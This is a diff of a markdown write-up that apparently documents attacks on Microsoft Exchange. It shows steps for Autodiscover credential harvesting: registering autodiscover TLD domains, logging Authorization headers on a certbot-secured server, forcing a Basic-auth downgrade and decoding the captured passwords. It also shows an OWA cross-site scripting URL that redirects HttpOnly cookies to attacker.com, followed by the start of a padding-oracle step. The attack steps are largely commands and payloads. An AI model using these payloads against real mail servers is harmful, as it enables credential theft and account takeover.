@@ -38,13 +38,16 @@ Back-off algorithm strips subdomains progressively. `user@company.example.com`: 
 ### Exploitation Technique
 
 **Step 1: Register TLD Domains**
+
 ```text
 autodiscover.com.br  autodiscover.fr  autodiscover.uk
 autodiscover.in  autodiscover.com.cn  autodiscover.{TLD}
 ```
+
 Full TLD list: <https://data.iana.org/TLD/tlds-alpha-by-domain.txt>
 
 **Step 2: HTTPS Server with Valid Certificate**
+
 ```bash
 certbot certonly --standalone -d autodiscover.example.tld
 # Configure to log all requests including Authorization headers
@@ -52,12 +55,14 @@ certbot certonly --standalone -d autodiscover.example.tld
 ```
 
 **Step 3: Auth Downgrade Response**
+
 ```
 HTTP/1.1 401 Unauthorized
 WWW-Authenticate: Basic realm="autodiscover"
 ```
 
 **Step 4: Harvest Credentials**
+
 ```bash
 # Credentials arrive as Base64-encoded Authorization headers
 echo "dXNlckBjb21wYW55LmNvbTpQQHNzdzByZA==" | base64 -d
@@ -152,16 +157,19 @@ Padding oracle runs offline. Victim's browser no longer required.
 ### Full Exploitation Chain
 
 **Step 1: Send malicious link**
+
 ```
 https://exchange.target.example.com/owa/auth/frowny.aspx?app=people&et=ServerError&esrc=MasterPage&te=\&refurl=}}};document.cookie='X-AnonResource-Backend=attacker.com';//
 ```
 
 **Step 2: Capture HttpOnly cookies on attacker server**
+
 ```
 Cookie: cadata=<encrypted_blob>; cadataKey=<rsa_encrypted>; cadataIV=<rsa_encrypted>; cadataTTL=<encrypted>; cadataSig=<encrypted>
 ```
 
 **Step 3: Run Padding Oracle**
+
 ```bash
 # reason=0 → padding error; reason=2 → valid padding
 # ~256 × 16 = 4096 requests per block on average
